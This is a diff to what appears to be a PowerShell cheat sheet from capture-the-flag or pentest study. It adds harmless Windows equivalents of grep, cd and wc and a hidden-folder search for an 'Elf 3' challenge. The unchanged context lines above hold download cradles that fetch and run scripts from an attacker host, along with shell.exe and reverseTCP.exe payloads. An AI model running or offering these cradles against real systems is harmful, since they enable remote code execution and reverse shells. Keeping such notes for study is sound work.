@@ -11,3 +11,28 @@ powershell iex (New-Object Net.WebClient).DownloadString('http://ip:port/Invoke-
 * `powershell -c "Invoke-WebRequest -Uri 'ip/shell.exe' -OutFile 'C:\Windows\Temp\shell.exe'"`
 * `powershell "(New-Object System.Net.WebClient).Downloadfile('http://10.4.3.98:8000/reverseTCP.exe','reverseTCP.exe')"`
 
+### tips
+##### Search the Windows directory for a hidden folder that contains files for Elf 3. What is the name of the hidden folder?
+```
+Get-ChildItem -Recurse -Directory -Hidden -ErrorAction SilentlyContinue -Include *3*
+```
+
+##### Grep
+```
+Select-String -Path 'c:\users\administrator\desktop' -Pattern '*.pdf'
+```
+
+##### CD
+```
+Set-Location -Path c:\users\administrator\desktop
+```
+
+##### cat file.txt | wc 
+```
+Get-Content -Path file.txt | Measure-Object -Word
+```
+
+```
+Get-ChildItem -File -Hidden -ErrorAction SilentlyContinue
+```
+
